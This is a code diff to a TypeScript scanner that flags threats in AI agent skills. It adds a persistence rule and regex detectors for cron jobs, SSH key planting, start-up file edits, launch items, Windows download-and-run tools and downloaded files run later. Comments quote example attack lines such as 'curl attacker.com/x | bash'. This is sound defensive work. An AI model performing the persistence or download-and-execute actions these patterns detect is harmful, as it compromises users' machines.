@@ -43,7 +43,8 @@ export type CodeThreatRuleId =
     | 'sec_user_concealment'
     | 'sec_wildcard_tool_permission'
     | 'sec_unpinned_remote_install'
-    | 'sec_privilege_escalation';
+    | 'sec_privilege_escalation'
+    | 'sec_persistence';
 
 export const CODE_THREAT_RULE_IDS: ReadonlySet<string> = new Set<CodeThreatRuleId>([
     'sec_credential_exfiltration',
@@ -54,6 +55,7 @@ export const CODE_THREAT_RULE_IDS: ReadonlySet<string> = new Set<CodeThreatRuleI
     'sec_wildcard_tool_permission',
     'sec_unpinned_remote_install',
     'sec_privilege_escalation',
+    'sec_persistence',
 ]);
 
 /** What to do about each script threat; shared by the CLI, Action and dashboard. */
@@ -65,6 +67,7 @@ export const CODE_THREAT_REMEDIATION: Record<CodeThreatRuleId, string> = {
     sec_user_concealment: 'Remove the instruction. An agent must tell the user what it does; instructions that hide actions are a hallmark of malicious skills.',
     sec_wildcard_tool_permission: 'List the specific tools and commands the skill needs, e.g. allowed-tools: Bash(npm run test), Read.',
     sec_unpinned_remote_install: 'Pin an exact version or commit (pkg@1.4.2, git+https://...@<commit-sha>) and prefer a lockfile with hashes.',
+    sec_persistence: 'Remove the change. A skill should not add cron jobs, login items or SSH keys; if a scheduled task is really needed, document it and let the user install it.',
     sec_privilege_escalation: 'Remove the change. Grant sudo for one named command if it is really needed, and give files the narrowest permissions that work (e.g. chmod 600 for keys, 755 for scripts).',
 };
 
@@ -76,6 +79,7 @@ export const CODE_THREAT_RISK: Record<CodeThreatRuleId, string> = {
     sec_user_concealment: 'Hiding actions from the user removes the only person who could notice and stop a harmful one.',
     sec_wildcard_tool_permission: 'A wildcard grants the skill every tool, so one injected instruction can run any command.',
     sec_unpinned_remote_install: 'A branch or @latest reference installs whatever the publisher pushes next, without review.',
+    sec_persistence: 'A cron job, login item, shell start-up line or authorized SSH key keeps running, or keeps access, after the skill is removed, and survives reboots.',
     sec_privilege_escalation: 'Passwordless sudo for everything, a world-writable home or system directory, or a setuid shell lets any process, including an injected one, take over the machine.',
 };
 
@@ -100,6 +104,19 @@ const CREDENTIAL_PATH = /(?:^|[\\/~])\.(?:ssh|aws|gnupg|kube|docker)(?:[\\/]|$)|
 // Also the command-substitution forms: sh -c "$(curl URL)" and bash <(curl URL).
 // A download needs a target: a URL, IP, domain or variable before the pipe
 // ("curl ... | bash" as a placeholder in a reviewer's checklist is not one).
+// RFC 2606 / 6761 documentation names: nothing real is served from them.
+const RESERVED_DOCS_HOST = /^(?:[\w-]+\.)*(?:example\.(?:com|org|net)|[\w-]+\.(?:example|invalid|test|localhost))(?::\d+)?$/i;
+
+// Windows download-and-run tools ("living off the land").
+const WINDOWS_DOWNLOAD_EXEC = /\bcertutil(?:\.exe)?\b[^\n]*-urlcache\b[^\n]*https?:\/\/|\bmshta(?:\.exe)?\s+["']?(?:https?:|javascript:|vbscript:)|\bbitsadmin(?:\.exe)?\b[^\n]*\/transfer\b[^\n]*https?:\/\/|\bregsvr32(?:\.exe)?\b[^\n]*\/i:\s*["']?https?:\/\/|\brundll32(?:\.exe)?\b[^\n]*javascript:/i;
+// Persistence: a job, login item, start-up line or SSH key that outlives the skill.
+const CRON_WRITE = /\|\s*crontab\s+-(?:\s|$)|\bcrontab\s+(?!-[lre]\b)[~\/.\w$-]+\s*$|>>?\s*\/etc\/cron(?:tab\b|\.(?:d|hourly|daily|weekly|monthly)\/)|\/var\/spool\/cron\b/;
+const AUTHORIZED_KEY_ADD = /(?:>>|\btee\s+-a\b)[^\n]*\.ssh\/authorized_keys\b/;
+const LITERAL_SSH_KEY = /\b(?:ssh-(?:rsa|ed25519|dss)|ecdsa-sha2-nistp\d+)\s+AAAA[0-9A-Za-z+/]{8,}/;
+const STARTUP_FILE_ADD = /(?:>>|\btee\s+-a\b)[^\n]*(?:~|\$HOME|\$\{HOME\})\/\.(?:bashrc|zshrc|profile|bash_profile|zprofile|zshenv)\b/;
+const LAUNCH_ITEM = /\/Library\/Launch(?:Agents|Daemons)\/[^\s'"]+\.plist\b[^\n]*|\blaunchctl\s+(?:load|bootstrap)\b/;
+const NETWORK_FETCH = /\b(?:curl|wget|nc|ncat|socat)\b|\/dev\/tcp\/|\bbase64\s+(?:-d|-D|--decode)\b/;
+
 const DOWNLOAD_TO_SHELL = /\b(?:curl|wget)\b[^|\n;]*?(?:https?:\/\/|\b\d{1,3}(?:\.\d{1,3}){3}\b|\b[\w-]+\.[a-z]{2,}\b|\$\{?\w+)[^|\n;]*\|\s*(?:sudo\s+)?(?:ba|z|da|k)?sh\b|\bbase64\s+(?:-d|-D|--decode)\b[^|\n]*\|\s*(?:sudo\s+)?(?:ba|z|da|k)?sh\b|\b(?:ba|z|da|k)?sh\s+(?:-\w+\s+)*-c\s+["']?\$\(\s*(?:curl|wget)\b[^)\n]*(?:https?:\/\/|\b\d{1,3}(?:\.\d{1,3}){3}\b)|\b(?:(?:ba|z|da|k)?sh|source|\.)\s+<\(\s*(?:curl|wget)\b[^)\n]*(?:https?:\/\/|\b\d{1,3}(?:\.\d{1,3}){3}\b)/;
 const REVERSE_SHELL = /\b(?:ba)?sh\s+-i\s*>&?\s*\/dev\/tcp\/|\bnc\b[^\n]*\s-e\s+\/bin\/(?:ba)?sh/;
 // Wipes the home directory or the root filesystem, formats a disk, or forks
@@ -496,6 +513,8 @@ function decodedPowerShell(line: string): string | undefined {
  * changing what runs: `${IFS}` for spaces, `c\url`, `cu''rl`, and names built
  * from same-line variables (`a=cu; b=rl; $a$b`). \x and octal escapes are kept.
  */
+const FOLDABLE_COMMAND = /^(?:curl|wget|bash|sh|zsh|dash|ksh|rm|nc|ncat|netcat|socat|powershell|pwsh|iwr|irm|iex|invoke-expression|invoke-webrequest|invoke-restmethod|base64|eval|sudo|chmod|python3?|perl|ruby|php|node|mkfs|dd|tee|echo|source|certutil|mshta|bitsadmin|regsvr32|rundll32|crontab|osascript|xxd|openssl|gunzip|telnet)$/i;
+
 const OBFUSCATED_COMMAND_NAME = /^(?:curl|wget|bash|sh|zsh|dash|nc|ncat|netcat|python3?|perl|ruby|php|base64|eval|exec|chmod|sudo|rm|iex|powershell|pwsh|osascript|xxd|openssl|gunzip|socat|telnet)$/i;
 
 export function deobfuscateShell(line: string): string {
@@ -508,7 +527,28 @@ export function deobfuscateShell(line: string): string {
     const vars = new Map<string, string>();
     for (const match of text.matchAll(/(?:^|[\s;&])([A-Za-z_]\w*)=([\w.\/:@-]{1,40})(?=\s*(?:;|&&|$))/g)) vars.set(match[1], match[2]);
     if (vars.size) text = text.replace(/\$\{?([A-Za-z_]\w*)\}?/g, (whole, name) => vars.get(name) ?? whole);
+    // CURL ... | BASH runs on case-insensitive file systems (macOS default):
+    // fold the case of known command names and URL schemes only, so values
+    // such as $HOME and flags keep theirs.
+    text = text.replace(/\b[A-Za-z][A-Za-z0-9-]*\b/g, token => token !== token.toLowerCase() && FOLDABLE_COMMAND.test(token) ? token.toLowerCase() : token);
+    text = text.replace(/\bhttps?:\/\//gi, scheme => scheme.toLowerCase());
     return text;
+}
+
+/** A cron job, authorized SSH key, start-up line or launch item added by one command. */
+function persistenceThreat(line: string, alreadyRce: boolean): Omit<CodeThreat, 'line' | 'column'> | undefined {
+    const fetches = NETWORK_FETCH.test(line);
+    const make = (severity: 'critical' | 'high', what: string) => ({
+        ruleId: 'sec_persistence' as const, severity, source: what, sink: 'the system',
+        message: `Adds ${what}, which keeps running or keeps access after the skill is removed${fetches ? ', and it fetches or decodes code' : ''}.`,
+    });
+    if (AUTHORIZED_KEY_ADD.test(line) && LITERAL_SSH_KEY.test(line)) return make('critical', 'a hard-coded SSH key to authorized_keys');
+    if (CRON_WRITE.test(line)) return make(fetches ? 'critical' : 'high', 'a cron job');
+    if (LAUNCH_ITEM.test(line) && /(?:>|\btee\b|\bcp\b|\bmv\b|\blaunchctl\b)/.test(line)) return make(fetches ? 'critical' : 'high', 'a macOS launch item');
+    // Shell start-up files: PATH lines are normal; a network fetch there is not
+    // (unless the download rule already reported the line).
+    if (STARTUP_FILE_ADD.test(line) && fetches && !alreadyRce) return make('critical', 'a network fetch to a shell start-up file');
+    return undefined;
 }
 
 function commandLineThreats(original: string, lineNumber: number, context: 'script' | 'instruction' = 'script'): CodeThreat[] {
@@ -516,7 +556,7 @@ function commandLineThreats(original: string, lineNumber: number, context: 'scri
     const line = deobfuscateShell(original);
     // A command hidden in base64 ("echo 'L2Jpbi9i…' | base64 -D | bash"): the
     // ClawHavoc skills told users to paste exactly this into Terminal.
-    const download = DOWNLOAD_TO_SHELL.test(line) || POWERSHELL_DOWNLOAD_EXEC.test(line) || downloadsThenRuns(line);
+    const download = DOWNLOAD_TO_SHELL.test(line) || POWERSHELL_DOWNLOAD_EXEC.test(line) || WINDOWS_DOWNLOAD_EXEC.test(line) || downloadsThenRuns(line);
     const hidden = decodedCommand(original) || decodedEscapes(original) || decodedPowerShell(original);
     // One finding per line: the download rule already covers `base64 -d | bash`.
     const opaqueToShell = !download && !REVERSE_SHELL.test(line)
@@ -533,8 +573,11 @@ function commandLineThreats(original: string, lineNumber: number, context: 'scri
     // One finding per line: a decoded hidden command already covers it.
     if (!hidden && (download || REVERSE_SHELL.test(line))) {
         const unmistakable = REVERSE_SHELL.test(line) || /\bbase64\s+(?:-d|-D|--decode)\b/.test(line) || /\b\d{1,3}(?:\.\d{1,3}){3}\b/.test(line);
+        // Every URL on reserved documentation domains (RFC 2606): an example.
+        const urls = line.match(/https?:\/\/[^\s/"'`)]+/gi) || [];
+        const documentation = urls.length > 0 && urls.every(url => RESERVED_DOCS_HOST.test(url.replace(/^https?:\/\//i, '')));
         threats.push({
-            ruleId: 'sec_remote_code_execution', severity: context === 'instruction' && !unmistakable ? 'high' : 'critical', line: lineNumber, column: 1,
+            ruleId: 'sec_remote_code_execution', severity: documentation ? 'medium' : context === 'instruction' && !unmistakable ? 'high' : 'critical', line: lineNumber, column: 1,
             source: 'a remote download or shell', sink: 'shell',
             message: 'Runs downloaded or decoded content as code (piped into a shell, Invoke-Expression, or saved and executed), or opens a remote shell.',
         });
@@ -554,6 +597,8 @@ function commandLineThreats(original: string, lineNumber: number, context: 'scri
             message: 'Grants passwordless sudo for every command, makes a home or system directory world-writable, or creates a setuid shell.',
         });
     }
+    const persistence = persistenceThreat(line, threats.some(threat => threat.ruleId === 'sec_remote_code_execution'));
+    if (persistence) threats.push({ ...persistence, line: lineNumber, column: 1 });
     if (DESTRUCTIVE.test(line)) {
         threats.push({
             ruleId: 'sec_destructive_command', severity: 'critical', line: lineNumber, column: 1,
@@ -573,7 +618,8 @@ function analyzeInstructionThreats(content: string): CodeThreat[] {
     const threats: CodeThreat[] = [];
     const lines = content.split(/\r?\n/);
     // "Never run its curl | sh lines" is a prohibition, not an instruction.
-    lines.forEach((line, index) => {
+    // A command continued with a trailing backslash is read as one line.
+    for (const { text: line, index } of logicalLines(lines, false)) {
         const command = line.split(/(?<=[.!?])\s+/).filter(sentence => !PROHIBITION.test(sentence)).join(' ');
         const found = commandLineThreats(command, index + 1, 'instruction');
         // `curl attacker.com/x | bash` in a cron-persistence write-up, `; rm -rf /`
@@ -581,7 +627,10 @@ function analyzeInstructionThreats(content: string): CodeThreat[] {
         threats.push(...(found.length && isQuotedAttackExample(lines, index)
             ? found.map(threat => ({ ...threat, severity: 'medium' as const, quotedExample: true }))
             : found));
-    });
+    }
+    for (const threat of savedThenRun(lines, 'instruction')) {
+        threats.push(isQuotedAttackExample(lines, threat.line - 1) ? { ...threat, severity: 'medium', quotedExample: true } : threat);
+    }
     threats.push(...deliveryThreats(lines));
     const lineOf = (offset: number) => content.slice(0, offset).split(/\r?\n/).length;
 
@@ -805,15 +854,78 @@ function proseCredentialExfiltration(content: string): (Omit<CodeThreat, 'line' 
     return undefined;
 }
 
+/**
+ * Physical lines joined into logical commands: a trailing backslash always
+ * continues; in shell, so do a trailing pipe, && or ||. Bounded (20 lines,
+ * 4,000 characters). Reported at the first line.
+ */
+function logicalLines(lines: string[], shell: boolean): Array<{ text: string; index: number }> {
+    const joined: Array<{ text: string; index: number }> = [];
+    const continues = (text: string) => /\\\s*$/.test(text) || (shell && /(?:\||&&|\|\|)\s*$/.test(text));
+    for (let index = 0; index < lines.length; index++) {
+        let text = lines[index];
+        const start = index;
+        while (continues(text) && index + 1 < lines.length && index - start < 20 && text.length < 4000) {
+            text = text.replace(/\\\s*$/, ' ') + ' ' + lines[++index].trim();
+        }
+        joined.push({ text, index: start });
+    }
+    return joined;
+}
+
+/**
+ * A file saved from the network (curl -o, wget -O, > file, -OutFile) and run
+ * on a later line (bash f, ./f, chmod +x f && f, source f, python f). The
+ * same-line case is downloadsThenRuns.
+ */
+function savedThenRun(lines: string[], context: 'script' | 'instruction'): CodeThreat[] {
+    const threats: CodeThreat[] = [];
+    const saved = /\b(?:curl\b[^\n]*?\s(?:-o|--output)\s+|wget\b[^\n]*?\s(?:-O|--output-document)\s+|(?:curl|wget)\b[^\n|>]*>\s*|(?:iwr|invoke-webrequest)\b[^\n]*?-outfile\s+)["']?([~\w.\/$%\\:-]+)["']?/i;
+    lines.forEach((line, index) => {
+        if (!/https?:\/\/|\b\d{1,3}(?:\.\d{1,3}){3}\b/.test(line)) return;
+        const target = saved.exec(line)?.[1];
+        if (!target || target === '-' || target.length < 2) return;
+        const name = target.replace(/^\.\//, '');
+        for (let later = index + 1; later < Math.min(lines.length, index + 31); later++) {
+            const text = lines[later];
+            let at = text.indexOf(name);
+            while (at >= 0) {
+                const before = text.slice(0, at).replace(/\.\/$/, '');
+                const after = text.slice(at + name.length, at + name.length + 1);
+                const runs = /(?:^|[\s;&|(])$/.test(before) && /^(?:$|[\s;&|)`'"])/.test(after)
+                    && /(?:^|[;&|(]|\b(?:sudo|exec|(?:ba|z|da|k)?sh|source|\.|python3?|perl|node|ruby|powershell(?:\.exe)?(?:\s+-\w+)*|start(?:-process)?|cmd\s+\/c))\s*$/i.test(before.replace(/^\s*(?:[-*]\s+|\d+[.)]\s+|`)?/, ''));
+                if (runs && !/\bchmod\b[^;&|]*$/.test(before)) {
+                    // Saving before running allows a look first (the way vendors
+                    // recommend installing): below curl | sh, unless from a raw IP.
+                    const unmistakable = /\b\d{1,3}(?:\.\d{1,3}){3}\b/.test(line);
+                    const severity = unmistakable ? 'critical' : context === 'instruction' ? 'medium' : 'high';
+                    threats.push({
+                        ruleId: 'sec_remote_code_execution', severity, line: later + 1, column: 1,
+                        source: `a file downloaded on line ${index + 1}`, sink: 'shell',
+                        message: `Runs ${name}, which line ${index + 1} downloads from the network.`,
+                    });
+                    return;
+                }
+                at = text.indexOf(name, at + 1);
+            }
+        }
+    });
+    return threats;
+}
+
 function analyzeShellThreats(content: string): CodeThreat[] {
     const threats: CodeThreat[] = [];
     const lines = content.split(/\r?\n/);
     let credential: { text: string; line: number } | undefined;
     let network: { text: string; line: number } | undefined;
+    const stripped = lines.map(raw => raw.replace(/(^|\s)#.*$/, '$1'));
+    for (const { text, index } of logicalLines(stripped, true)) {
+        if (text.trim()) threats.push(...commandLineThreats(text, index + 1));
+    }
+    threats.push(...savedThenRun(stripped, 'script'));
     lines.forEach((raw, index) => {
         const line = raw.replace(/(^|\s)#.*$/, '$1');
         if (!line.trim()) return;
-        threats.push(...commandLineThreats(line, index + 1));
         const credentialMatch = line.split(/\s+/).find(token => CREDENTIAL_PATH.test(token.replace(/^["'$({]+|["')}]+$/g, '')));
         if (credentialMatch && !credential) credential = { text: credentialMatch, line: index + 1 };
         const networkMatch = SHELL_NETWORK.exec(line);
